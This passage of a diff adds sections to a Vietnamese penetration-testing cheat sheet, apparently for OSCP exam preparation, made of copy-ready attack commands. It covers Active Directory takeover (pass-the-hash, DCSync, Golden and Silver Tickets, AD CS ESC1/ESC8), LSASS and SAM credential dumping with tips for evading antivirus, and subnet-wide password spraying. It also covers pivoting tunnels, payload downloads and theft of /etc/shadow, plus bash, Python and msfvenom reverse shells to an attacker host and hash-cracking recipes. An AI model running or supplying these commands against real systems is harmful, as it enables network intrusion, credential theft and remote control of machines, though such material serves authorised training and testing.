+impacket-psexec Administrator@IP -hashes :NTLM_HASH
+xfreerdp /u:Administrator /pth:NTLM_HASH /v:IP /cert-ignore
+
+impacket-getTGT corp.local/user:pass -dc-ip DC_IP
+export KRB5CCNAME=user.ccache
+impacket-psexec -k -no-pass corp.local/user@TARGET</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">ACL Abuse</div>
+<pre><code><span class="c-c"># GenericAll → Domain Admins</span>
+net rpc group addmem "Domain Admins" john -U "CORP/john%Password" -S DC_IP
+
+<span class="c-c"># WriteDACL → DCSync → dump all hash</span>
+Add-DomainObjectAcl -TargetIdentity "DC=corp,DC=local" -PrincipalIdentity john -Rights DCSync
+impacket-secretsdump corp.local/john:pass@DC_IP
+
+<span class="c-c"># ForceChangePassword</span>
+net rpc password TARGET_USER "NewP@ss123!" -U "CORP/attacker%AttackerPass" -S DC_IP
+
+<span class="c-c"># GenericWrite → Targeted Kerberoasting</span>
+Set-DomainObject -Identity TARGET_USER -Set @{serviceprincipalname='fake/spn'} -Verbose
+impacket-GetUserSPNs corp.local/attacker:pass -dc-ip DC_IP -request</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Silver Ticket &amp; Golden Ticket</div>
+<pre><code><span class="c-c"># Silver Ticket (cần service account hash)</span>
+impacket-lookupsid corp.local/user:pass@DC_IP | grep "Domain SID"
+impacket-ticketer -nthash SERVICE_NTLM_HASH -domain-sid S-1-5-21-XXXX \
+  -domain corp.local -spn cifs/TARGET.corp.local Administrator
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass corp.local/Administrator@TARGET.corp.local
+
+<span class="c-c"># Golden Ticket (cần krbtgt hash)</span>
+impacket-secretsdump corp.local/Administrator:pass@DC_IP | grep krbtgt
+impacket-ticketer -nthash KRBTGT_HASH -domain-sid S-1-5-21-XXXX -domain corp.local Administrator
+export KRB5CCNAME=Administrator.ccache; impacket-psexec -k -no-pass corp.local/Administrator@DC_IP
+kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-... /krbtgt:HASH /ptt</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S17: AD CS -->
+<div class="sec" id="s17">
+<div class="sh" onclick="tog(this)"><span class="si2">📜</span><h2>AD CS / Certipy (ESC1-ESC8) + Delegation + LAPS</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="al ad">ESC1 là lỗi phổ biến nhất trong OSCP 2024! Luôn check AD CS khi vào domain.</div>
+<div class="sub"><div class="stt">ESC1 — SAN Bypass → Domain Admin</div>
+<pre><code>certipy find -u user@corp.local -p pass -dc-ip DC_IP -vulnerable -stdout
+
+certipy req -u user@corp.local -p pass -ca CORP-CA \
+  -template VulnerableTemplate \
+  -upn administrator@corp.local -dc-ip DC_IP
+<span class="c-c"># → administrator.pfx</span>
+
+certipy auth -pfx administrator.pfx -dc-ip DC_IP
+<span class="c-c"># → NT hash → Pass-the-Hash ngay!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">ESC8 — NTLM Relay đến AD CS</div>
+<pre><code>impacket-ntlmrelayx -t http://CA_SERVER/certsrv/certfnsh.asp \
+  -smb2support --adcs --template DomainController
+sudo responder -I tun0</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Delegation Attacks</div>
+<pre><code><span class="c-c"># Tìm unconstrained delegation</span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $True} -Properties TrustedForDelegation
+
+<span class="c-c"># Constrained delegation khai thác</span>
+impacket-getST -spn cifs/TARGET.corp.local corp.local/svcaccount \
+  -hashes :SERVICE_NTLM_HASH -impersonate Administrator -dc-ip DC_IP
+export KRB5CCNAME=Administrator@cifs_TARGET.ccache
+impacket-psexec -k -no-pass corp.local/Administrator@TARGET.corp.local</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">LAPS — Đọc Local Admin Password</div>
+<pre><code>ldapsearch -x -H ldap://DC_IP -b "dc=corp,dc=local" -D "user@corp.local" -w pass \
+  "(ms-mcs-AdmPwdExpirationTime=*)" ms-mcs-AdmPwd
+Get-ADComputer -Filter * -Properties ms-mcs-AdmPwd | Select Name,ms-mcs-AdmPwd
+netexec ldap DC_IP -u user -p pass --module laps</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S18: CREDS -->
+<div class="sec" id="s18">
+<div class="sh" onclick="tog(this)"><span class="si2">🔑</span><h2>Dump Credentials &amp; Spray</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Windows — Mimikatz &amp; Secretsdump</div>
+<pre><code>privilege::debug
+sekurlsa::logonpasswords
+lsadump::sam
+lsadump::dcsync /domain:CORP.LOCAL /all /csv
+
+<span class="c-c"># LSASS dump KHÔNG cần Mimikatz (tránh AV detection):</span>
+<span class="c-c"># Method 1: comsvcs.dll (Windows built-in)</span>
+Get-Process lsass | Select Id    <span class="c-c"># lấy PID</span>
+rundll32 C:\Windows\System32\comsvcs.dll, MiniDump &lt;PID&gt; C:\temp\lsass.dmp full
+<span class="c-c"># Method 2: ProcDump (Sysinternals)</span>
+.\procdump.exe -accepteula -ma lsass.exe C:\temp\lsass.dmp
+<span class="c-c"># Trên Kali đọc .dmp:</span>
+pypykatz lsa minidump lsass.dmp    <span class="c-c"># pip install pypykatz</span>
+
+reg save HKLM\SAM C:\temp\sam.hive; reg save HKLM\SYSTEM C:\temp\system.hive
+impacket-secretsdump -sam sam.hive -system system.hive LOCAL
+
+impacket-secretsdump DOMAIN/Administrator:pass@IP
+impacket-secretsdump -hashes :NTLM_HASH DOMAIN/Administrator@IP</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Linux — Tìm Credentials</div>
+<pre><code>grep -r "password" /etc /home /var/www 2>/dev/null | grep -v "Binary\|#"
+find / -name "*.conf" -o -name ".env" 2>/dev/null | xargs grep -l "pass" 2>/dev/null
+cat ~/.bash_history | grep -i "pass\|ssh\|mysql\|ftp"</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Credential Spray Toàn Subnet</div>
+<pre><code>netexec smb   192.168.1.0/24 -u Administrator -p Password123 --continue-on-success
+netexec smb   192.168.1.0/24 -u Administrator -H NTLM_HASH   --continue-on-success
+netexec winrm 192.168.1.0/24 -u user -p pass  --continue-on-success
+netexec ssh   192.168.1.0/24 -u user -p pass  --continue-on-success
+
+evil-winrm -i IP -u Administrator -H NTLM_HASH
+impacket-psexec Administrator@IP -hashes :NTLM_HASH</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S19: PIVOTING -->
+<div class="sec" id="s19">
+<div class="sh" onclick="tog(this)"><span class="si2">🔀</span><h2>Pivoting — Chisel / SSH / Ligolo-ng</h2><span class="ti">▼</span></div>
+<div class="sb">
+
+<div class="sub"><div class="stt">SSH -L (Local Port Forward) — truy cập 1 service cụ thể</div>
+<pre style="font-size:12px"><code><span class="c-c"># Cú pháp: ssh -L LOCAL_PORT:TARGET_IP:TARGET_PORT user@PIVOT_IP</span>
+<span class="c-c">#                   │           │            │          │</span>
+<span class="c-c">#                   │           │            │          └── IP của PIVOT (máy bạn SSH vào)</span>
+<span class="c-c">#                   │           │            └─────────────── port service trên TARGET</span>
+<span class="c-c">#                   │           └──────────────────────────── IP TARGET (PIVOT thấy được)</span>
+<span class="c-c">#                   └──────────────────────────────────────── port mở trên Kali (tự chọn)</span>
+
+<span class="c-c"># VD: Kali=10.10.10.5 · PIVOT=10.10.10.10 (user:student) · TARGET web=192.168.1.20:80</span>
+ssh -L 8080:192.168.1.20:80 student@10.10.10.10   <span class="c-c"># [KALI] chạy lệnh này</span>
+<span class="c-c"># → Kali mở port 8080. Vào localhost:8080 = thực ra xem web 192.168.1.20:80</span>
+
+curl http://localhost:8080            <span class="c-c"># [KALI] dùng tunnel</span>
+gobuster dir -u http://localhost:8080 -w /usr/share/wordlists/dirb/common.txt
+evil-winrm -i 127.0.0.1 -u Administrator -p 'Pass123'  <span class="c-c"># WinRM (port 5985)</span>
+
+<span class="c-c"># Forward nhiều port cùng lúc:</span>
+ssh -L 8080:192.168.1.20:80 -L 5985:192.168.1.20:5985 -L 3306:192.168.1.20:3306 student@10.10.10.10
+ssh -N -f -L 8080:192.168.1.20:80 student@10.10.10.10   <span class="c-c"># -N -f = chạy ngầm</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">SSH -D (Dynamic SOCKS5) — scan toàn mạng</div>
+<pre><code><span class="c-c"># Cú pháp: ssh -D LOCAL_PORT user@PIVOT_IP</span>
+<span class="c-c"># → Kali mở SOCKS5 proxy. Mọi tool dùng proxy này đi ra từ IP của PIVOT</span>
+
+ssh -D 1080 student@10.10.10.10   <span class="c-c"># [KALI]</span>
+<span class="c-c"># Sau đó sửa /etc/proxychains4.conf: socks5 127.0.0.1 1080</span>
+
+proxychains nmap -sT -Pn --open -p 22,80,443,445,3389 192.168.1.0/24  <span class="c-c"># bắt buộc -sT -Pn</span>
+proxychains netexec smb 192.168.1.0/24 -u Administrator -p 'Password123'
+proxychains evil-winrm -i 192.168.1.20 -u Administrator -p 'Password123'
+ssh -N -f -D 1080 student@10.10.10.10   <span class="c-c"># chạy ngầm</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">SSH -R (Reverse) — TARGET không reach Kali trực tiếp</div>
+<pre><code><span class="c-c"># Chạy TRÊN TARGET — TARGET chủ động SSH về Kali</span>
+<span class="c-c"># Cú pháp: ssh -R KALI_PORT:127.0.0.1:KALI_PORT user@KALI_IP</span>
+<span class="c-c"># VD: TARGET=192.168.1.20, Kali=10.10.10.5 (user:kali)</span>
+
+ssh -R 4444:127.0.0.1:4444 kali@10.10.10.5   <span class="c-c"># [TARGET] chạy lệnh này</span>
+<span class="c-c"># → Kali mở port 4444</span>
+
+<span class="c-c"># [KALI] nhận shell:</span>
+nc -lvnp 4444
+<span class="c-c"># [TARGET] gửi shell về localhost (SSH tự forward về Kali):</span>
+bash -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">proxychains4.conf — cấu hình</div>
+<pre><code>dynamic_chain          <span class="c-c"># bỏ qua proxy dead</span>
+quiet_mode             <span class="c-c"># tắt verbose (nmap sẽ in rác terminal nếu không có)</span>
+#proxy_dns             <span class="c-c"># COMMENT ra — tránh DNS timeout với nmap/netexec</span>
+[ProxyList]
+socks5  127.0.0.1 1080   <span class="c-c"># layer 1 (Chisel/SSH -D tạo)</span>
+socks5  127.0.0.1 1081   <span class="c-c"># layer 2 (thêm khi có hop thứ 2)</span>
+<span class="c-c"># Bắt buộc: nmap -sT (không -sS) + -Pn qua proxychains</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Chisel — 1 Hop (IP cụ thể)</div>
+<div class="tw"><table>
+<tr><th>Vị trí trong lệnh client</th><th>Điền gì</th><th>Ví dụ</th></tr>
+<tr><td><code>SERVER_IP:PORT</code></td><td>IP:port của Kali chisel server</td><td>10.10.10.5:8989</td></tr>
+<tr><td><code>R:1080:socks</code></td><td>R=reverse, 1080=port SOCKS5 mở trên KALI</td><td>R:1080:socks</td></tr>
+</table></div>
+<pre><code><span class="c-c"># Kali=10.10.10.5 · PIVOT=10.10.10.10 · Internal=192.168.1.0/24</span>
+
+./chisel server -p 8989 --reverse --socks5    <span class="c-c"># [KALI] chờ PIVOT kết nối</span>
+
+/tmp/chisel client 10.10.10.5:8989 R:1080:socks    <span class="c-c"># [PIVOT Linux]</span>
+C:\temp\chisel.exe client 10.10.10.5:8989 R:1080:socks  <span class="c-c"># [PIVOT Windows]</span>
+<span class="c-c"># → Kali console: "session#1 Connected to 10.10.10.5:8989"</span>
+
+<span class="c-c"># proxychains.conf: socks5 127.0.0.1 1080</span>
+proxychains nmap -sT -Pn --open -p 22,80,443,445,3389 192.168.1.0/24
+proxychains netexec smb 192.168.1.0/24 -u Administrator -p 'Password123'</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Chisel — 2 Hop (Kali → PIVOT1 Linux → PIVOT2 Windows → AD)</div>
+<pre><code><span class="c-c"># Kali=10.10.10.5 · PIVOT1=10.10.10.10/192.168.1.10 · PIVOT2=192.168.1.20/172.16.1.10</span>
+
+<span class="c-c"># ═══ LAYER 1 ═══</span>
+./chisel server -p 8989 --reverse --socks5         <span class="c-c"># [KALI]</span>
+/tmp/chisel client 10.10.10.5:8989 R:1080:socks    <span class="c-c"># [PIVOT1] → SOCKS5 tại Kali:1080</span>
+<span class="c-c"># proxychains.conf: socks5 127.0.0.1 1080</span>
+proxychains nmap -sT -Pn -p 445,3389 192.168.1.0/24  <span class="c-c"># thấy PIVOT2</span>
+
+<span class="c-c"># ═══ LAYER 2 ═══</span>
+/tmp/chisel server -p 9999 --reverse --socks5 --host 0.0.0.0  <span class="c-c"># [PIVOT1] thêm --host 0.0.0.0!</span>
+C:\temp\chisel.exe client 192.168.1.10:9999 R:1081:socks       <span class="c-c"># [PIVOT2] dùng IP eth1 PIVOT1</span>
+<span class="c-c"># proxychains.conf thêm dòng: socks5 127.0.0.1 1081</span>
+proxychains nmap -sT -Pn -p 88,389,445 172.16.1.0/24  <span class="c-c"># DC subnet</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Chisel — Forward port cụ thể (không cần proxychains)</div>
+<pre><code><span class="c-c"># Thay vì SOCKS, forward thẳng port nội bộ về localhost Kali</span>
+<span class="c-c"># R:KALI_PORT:INTERNAL_IP:INTERNAL_PORT</span>
+
+/tmp/chisel client 10.10.10.5:8989 \
+  R:3306:192.168.1.20:3306 \   <span class="c-c"># Kali:3306 → 192.168.1.20:3306</span>
+  R:5985:192.168.1.20:5985 \   <span class="c-c"># Kali:5985 → 192.168.1.20:5985</span>
+  R:4444:0.0.0.0:4444           <span class="c-c"># PIVOT lắng nghe :4444 → relay về Kali:4444</span>
+
+mysql -h 127.0.0.1 -P 3306 -u root     <span class="c-c"># dùng thẳng localhost</span>
+evil-winrm -i 127.0.0.1 -u Administrator -p 'Pass'</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Ligolo-ng — Route thật (không cần proxychains)</div>
+<pre><code><span class="c-c"># BƯỚC 1: [KALI] Setup TUN (1 lần duy nhất)</span>
+sudo ip tuntap add user $(whoami) mode tun ligolo &amp;&amp; sudo ip link set ligolo up
+
+<span class="c-c"># BƯỚC 2: [KALI] Chạy proxy server</span>
+sudo ./proxy -selfcert -laddr 0.0.0.0:443
+<span class="c-c"># → "listening on 0.0.0.0:443" — giữ terminal này (đây là console)</span>
+
+<span class="c-c"># BƯỚC 3: [PIVOT] Kết nối về</span>
+./agent -connect 10.10.10.5:443 -ignore-cert        <span class="c-c"># Linux</span>
+.\agent.exe -connect 10.10.10.5:443 -ignore-cert    <span class="c-c"># Windows</span>
+<span class="c-c"># → [KALI console] "Agent joined. name=pivot1 remote=10.10.10.10:xxxxx"</span>
+
+<span class="c-c"># BƯỚC 4: [KALI console] Kích hoạt tunnel</span>
+<span class="c-c"># ligolo-ng » session  → chọn số</span>
+<span class="c-c"># ligolo-ng » ifconfig → tìm subnet mới (eth1: 192.168.1.10/24)</span>
+<span class="c-c"># ligolo-ng » start</span>
+
+<span class="c-c"># BƯỚC 5: [KALI] Terminal mới — thêm route</span>
+sudo ip route add 192.168.1.0/24 dev ligolo
+
+nmap -sS -p- 192.168.1.20                          <span class="c-c"># SYN scan bình thường!</span>
+evil-winrm -i 192.168.1.20 -u Administrator -p 'Pass'
+netexec smb 192.168.1.0/24 -u user -p pass
+
+<span class="c-c"># Nhận reverse shell từ vùng sâu (PIVOT lắng nghe, relay về Kali)</span>
+<span class="c-c"># ligolo-ng » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444</span>
+rlwrap nc -lvnp 4444                               <span class="c-c"># [KALI] listener</span>
+<span class="c-c"># [TARGET] bash -i &gt;&amp; /dev/tcp/PIVOT1_IP/4444 0&gt;&amp;1</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Windows netsh Port Forward (không cần Chisel)</div>
+<pre><code><span class="c-c"># [JUMP01 Windows] — cần SYSTEM/Admin</span>
+<span class="c-c"># Ví dụ: forward SMB của DC01 (172.16.1.5) ra JUMP01 (192.168.1.20) port 44500</span>
+netsh interface portproxy add v4tov4 listenport=44500 listenaddress=0.0.0.0 connectport=445 connectaddress=172.16.1.5
+netsh advfirewall firewall add rule name="pivot" protocol=TCP dir=in localport=44500 action=allow
+netsh interface portproxy show all    <span class="c-c"># kiểm tra</span>
+
+<span class="c-c"># [KALI] Dùng thẳng (đã qua tunnel vào JUMP01)</span>
+proxychains netexec smb 192.168.1.20:44500 -u Administrator -p pass
+
+<span class="c-c"># Xóa sau khi xong:</span>
+netsh interface portproxy delete v4tov4 listenport=44500 listenaddress=0.0.0.0</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+</div></div>
+
+<!-- S20: FILE TRANSFER -->
+<div class="sec" id="s20">
+<div class="sh" onclick="tog(this)"><span class="si2">📂</span><h2>File Transfer</h2><span class="ti">▼</span></div>
+<div class="sb">
+<pre><code><span class="c-c"># HTTP (Linux)</span>
+python3 -m http.server 80
+wget http://KALI/tool -O /tmp/tool; curl http://KALI/tool -o /tmp/tool
+
+<span class="c-c"># Windows download</span>
+certutil -urlcache -split -f http://KALI/tool.exe C:\temp\tool.exe
+powershell -c "iwr http://KALI/tool.exe -OutFile C:\temp\tool.exe"
+
+<span class="c-c"># SMB (khi HTTP bị block)</span>
+impacket-smbserver share . -smb2support
+copy \\KALI_IP\share\tool.exe C:\temp\
+
+<span class="c-c"># Base64 (không cần HTTP server)</span>
+base64 -w 0 /path/tool.exe                           <span class="c-c"># encode</span>
+echo "BASE64" | base64 -d > /tmp/tool.exe             <span class="c-c"># Linux decode</span>
+certutil -decode encoded.txt tool.exe                 <span class="c-c"># Windows decode</span>
+
+<span class="c-c"># Netcat</span>
+nc -lvnp 4444 > file.exe                              <span class="c-c"># [KALI] nhận</span>
+nc KALI_IP 4444 &lt; /path/to/file                      <span class="c-c"># [TARGET] gửi</span>
+
+<span class="c-c"># SCP</span>
+scp -i id_rsa /path/tool.exe user@TARGET:/tmp/
+scp -i id_rsa user@TARGET:/etc/shadow /tmp/
+
+<span class="c-c"># BITS (Windows, ít bị AV block)</span>
+bitsadmin /transfer job /download /priority high http://KALI/tool.exe C:\temp\tool.exe</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S21: REVERSE SHELL -->
+<div class="sec" id="s21">
+<div class="sh" onclick="tog(this)"><span class="si2">🌐</span><h2>Reverse Shell &amp; Shell Upgrade</h2><span class="ti">▼</span></div>
+<div class="sb">
+<pre><code>rlwrap nc -lvnp 4444  <span class="c-c"># listener</span>
+
+<span class="c-c"># Bash</span>
+bash -c 'bash -i &gt;&amp; /dev/tcp/KALI/4444 0&gt;&amp;1'
+
+<span class="c-c"># Python3</span>
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("KALI",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])'
+
+<span class="c-c"># msfvenom</span>
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f elf -o shell
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f exe -o shell.exe
+
+<span class="c-c"># Upgrade → PTY đầy đủ (arrow keys, Ctrl+C, tab completion)</span>
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+<span class="c-c"># Ctrl+Z → stty raw -echo → fg → export TERM=xterm</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S22: CRACKING -->
+<div class="sec" id="s22">
+<div class="sh" onclick="tog(this)"><span class="si2">🔐</span><h2>Password Cracking — Hashcat / John</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Nhận dạng hash — dấu hiệu + format file</div>
+<div class="tw"><table>
+<tr><th>Dấu hiệu</th><th>Loại</th><th>hashcat -m</th><th>john --format</th><th>File format (điền vào file)</th></tr>
+<tr><td><code>aad3b435b51404ee...</code> (32 hex)</td><td><b>NTLM</b></td><td>1000</td><td>nt</td><td>Chỉ 32 hex, mỗi hash 1 dòng</td></tr>
+<tr><td><code>jsmith::CORP:1122...:AA...</code></td><td><b>NTLMv2</b> (Responder)</td><td>5600</td><td>netntlmv2</td><td>Copy nguyên dòng từ Responder log</td></tr>
+<tr><td><code>$6$salt$hash...</code></td><td><b>sha512crypt</b> (Linux /etc/shadow)</td><td>1800</td><td>sha512crypt</td><td>unshadow /etc/passwd /etc/shadow &gt; combined.txt</td></tr>
+<tr><td><code>$krb5tgs$23$*user*...</code></td><td><b>Kerberoast</b></td><td>13100</td><td>krb5tgs</td><td>Output thẳng từ impacket-GetUserSPNs</td></tr>
+<tr><td><code>$krb5asrep$23$user@...</code></td><td><b>AS-REP Roast</b></td><td>18200</td><td>krb5asrep</td><td>Output từ impacket-GetNPUsers</td></tr>
+<tr><td><code>$keepass$2*31000*...</code></td><td>KeePass</td><td>13400</td><td>keepass</td><td>keepass2john db.kdbx → bỏ prefix "db:" cho hashcat</td></tr>
+<tr><td><code>$ANSIBLE_VAULT;1.1...</code></td><td>Ansible Vault</td><td>16900</td><td>—</td><td>ansible2john vault_file &gt; vault.hash</td></tr>
+<tr><td><code>$zip2$*...</code></td><td>ZIP</td><td>13600</td><td>zip</td><td>zip2john file.zip → dùng john thẳng (prefix phức tạp)</td></tr>
+<tr><td><code>$2y$/$2a$...</code></td><td>bcrypt</td><td>3200</td><td>bcrypt</td><td>Hash thuần</td></tr>
+<tr><td><code>$1$...</code></td><td>md5crypt</td><td>500</td><td>md5crypt</td><td>Hash thuần</td></tr>
+</table></div></div>
+
+<div class="sub"><div class="stt">Giải phẫu hash — cấu trúc từng loại</div>
+<div class="al" style="background:#0d1b2d;border-color:#1f6feb;color:#a5d6ff;margin-bottom:10px">
+Hiểu cấu trúc hash → không nhầm loại → không crack sai mode → tiết kiệm thời gian
+</div>
+<div class="tw"><table>
+<tr><th>Loại</th><th>Cấu trúc (màu = từng phần)</th><th>Giải thích</th></tr>
+
+<tr><td><b>NTLM</b></td>
+<td><code style="color:#ffa657">8846f7eaee8fb117ad06bdd830b7586c</code></td>
+<td>32 hex chars. <b>Không có prefix</b>. Thuần túy là MD4(Unicode(password)). Crack rất nhanh — không có salt!</td></tr>
+
+<tr><td><b>NTLMv2</b><br><small>(Responder)</small></td>
+<td><code><span style="color:#ff7b72">jsmith</span>::<span style="color:#ffa657">CORP</span>:<span style="color:#79c0ff">a1b2c3d4e5f6a7b8</span>:<span style="color:#56d364">aabbcc112233...</span>:<span style="color:#e6edf3">0101000000...</span></code></td>
+<td><span style="color:#ff7b72">username</span>::<span style="color:#ffa657">domain</span>:<span style="color:#79c0ff">NTLM challenge (8 bytes)</span>:<span style="color:#56d364">HMAC-MD5 response</span>:<span style="color:#e6edf3">blob (timestamp+clientnonce)</span><br>Copy NGUYÊN DÒNg từ Responder.db hoặc log</td></tr>
+
+<tr><td><b>sha512crypt</b><br><small>(Linux shadow)</small></td>
+<td><code><span style="color:#ffa657">$6$</span><span style="color:#79c0ff">rounds=5000$</span><span style="color:#56d364">saltsalt</span><span style="color:#e6edf3">$longhash86chars...</span></code></td>
+<td><span style="color:#ffa657">$6$</span> = sha-512. <span style="color:#79c0ff">rounds=N$</span> = số vòng lặp (optional, mặc định 5000). <span style="color:#56d364">salt</span> = tối đa 16 ký tự. <span style="color:#e6edf3">hash</span> = 86 ký tự base64.<br>⚠️ Rất chậm — không crack /etc/shadow, tìm cách khác</td></tr>
+
+<tr><td><b>bcrypt</b><br><small>(PHP/web)</small></td>
+<td><code><span style="color:#ffa657">$2y$</span><span style="color:#79c0ff">12$</span><span style="color:#56d364">SomeSalt22chars..</span><span style="color:#e6edf3">HashRest31chars.</span></code></td>
+<td><span style="color:#ffa657">$2y$</span> = bcrypt PHP (cũng có $2a$, $2b$). <span style="color:#79c0ff">12</span> = cost factor = 2^12 = 4096 vòng (12-14 phổ biến). <span style="color:#56d364">22 chars</span> = salt (base64). <span style="color:#e6edf3">31 chars</span> = hash.<br>⚠️ Cực chậm kể cả GPU — chỉ crack nếu password đơn giản</td></tr>
+
+<tr><td><b>md5crypt</b><br><small>($1$)</small></td>
+<td><code><span style="color:#ffa657">$1$</span><span style="color:#56d364">salt8chars</span><span style="color:#e6edf3">$hash22chars</span></code></td>
+<td><span style="color:#ffa657">$1$</span> = md5crypt. Salt tối đa 8 ký tự. Hash 22 ký tự base64. Nhanh hơn bcrypt nhưng vẫn chậm hơn NTLM</td></tr>
+
+<tr><td><b>Kerberoast</b><br><small>(TGS-REP)</small></td>
+<td><code><span style="color:#ffa657">$krb5tgs$23$</span><span style="color:#ff7b72">*svc_sql$</span><span style="color:#79c0ff">CORP.LOCAL$</span><span style="color:#56d364">corp.local/svc_sql*</span><span style="color:#e6edf3">$enc1$enc2</span></code></td>
+<td><span style="color:#ffa657">$krb5tgs$23$</span> = type (23=RC4). <span style="color:#ff7b72">username</span>. <span style="color:#79c0ff">realm</span>. <span style="color:#56d364">SPN</span> (service/host). <span style="color:#e6edf3">$enc1$enc2</span> = 2 phần encrypted bằng service account hash<br>Mode 13100. Nhiều lần thấy 13100 vs 18200 bị nhầm!</td></tr>
+
+<tr><td><b>AS-REP Roast</b><br><small>(TGT-REP)</small></td>
+<td><code><span style="color:#ffa657">$krb5asrep$23$</span><span style="color:#ff7b72">jsmith</span><span style="color:#79c0ff">@CORP.LOCAL</span>:<span style="color:#e6edf3">enc_data...</span></code></td>
+<td><span style="color:#ffa657">$krb5asrep$23$</span> = type. <span style="color:#ff7b72">username</span><span style="color:#79c0ff">@REALM</span>. Không có SPN (khác Kerberoast). Encrypted bằng user hash.<br>Mode 18200. User phải có "Do not require Kerberos preauthentication"</td></tr>
+
+<tr><td><b>KeePass</b></td>
+<td><code><span style="color:#ffa657">$keepass$2</span><span style="color:#ff7b72">*31000</span><span style="color:#79c0ff">*0</span><span style="color:#56d364">*seed32hex</span><span style="color:#e6edf3">*enc_data</span></code></td>
+<td><span style="color:#ffa657">$keepass$2</span> = KeePass2. <span style="color:#ff7b72">*rounds</span> = số vòng AES (cao → chậm). <span style="color:#79c0ff">*seed_len</span>. <span style="color:#56d364">*seed_hex</span>. <span style="color:#e6edf3">*enc</span>.<br>⚠️ keepass2john thêm prefix "dbname:" → phải sed bỏ trước khi crack bằng hashcat</td></tr>
+</table></div>
+
+<pre><code><span class="c-c"># Nhận dạng nhanh không cần nhớ</span>
+hash-identifier &lt;&lt;&lt; "PASTE_HASH_HERE"
+hashid "PASTE_HASH_HERE"
+<span class="c-c"># hashcat tự detect:</span>
+hashcat "PASTE_HASH_HERE"   <span class="c-c"># không có -m → gợi ý mode có thể dùng</span>
+
+<span class="c-c"># Phân biệt Kerberoast vs AS-REP:</span>
+<span class="c-c"># $krb5tgs$  → Kerberoast   -m 13100  (có TGS = service account)</span>
+<span class="c-c"># $krb5asrep$→ AS-REP Roast -m 18200  (có asrep = user account)</span>
+<span class="c-c"># Nhớ: tgs=13100  asrep=18200  (tgs &lt; asrep alphabetically)</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">Hashcat — crack và xem kết quả</div>
+<pre><code><span class="c-c"># Crack với wordlist:</span>
+hashcat -m 1000  ntlm.txt rockyou.txt              <span class="c-c"># NTLM</span>
+hashcat -m 5600  ntlmv2.txt rockyou.txt            <span class="c-c"># NTLMv2 từ Responder</span>
+hashcat -m 1800  combined.txt rockyou.txt          <span class="c-c"># sha512crypt (chậm, tránh dùng)</span>
+hashcat -m 13100 kerb.txt rockyou.txt              <span class="c-c"># Kerberoast</span>
+hashcat -m 18200 asrep.txt rockyou.txt             <span class="c-c"># AS-REP Roast</span>
+hashcat -m 13400 keepass_clean.txt rockyou.txt     <span class="c-c"># KeePass (bỏ prefix username:)</span>
+
+<span class="c-c"># Rules nếu không crack được thẳng:</span>
+hashcat -m 1000 ntlm.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+<span class="c-c"># Brute force (khi biết độ dài/pattern):</span>
+hashcat -m 1000 -a 3 ntlm.txt ?u?l?l?l?d?d?d?d   <span class="c-c"># dạng Abc1234</span>
+
+<span class="c-c"># Xem kết quả đã crack:</span>
+hashcat -m 1000 ntlm.txt --show
+<span class="c-c"># → 8846f7eaee8fb117ad06bdd830b7586c:password123</span>
+
+<span class="c-c"># VM không có GPU:</span>
+hashcat -m 1000 ntlm.txt rockyou.txt --force</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+
+<div class="sub"><div class="stt">John the Ripper — tự detect format, dùng cho file</div>
+<pre><code><span class="c-c"># John tự detect format (đôi khi sai → thêm --format=)</span>
+john --wordlist=rockyou.txt hash.txt
+john --format=nt --wordlist=rockyou.txt ntlm.txt          <span class="c-c"># NTLM</span>
+john --format=netntlmv2 --wordlist=rockyou.txt ntlmv2.txt <span class="c-c"># NTLMv2</span>
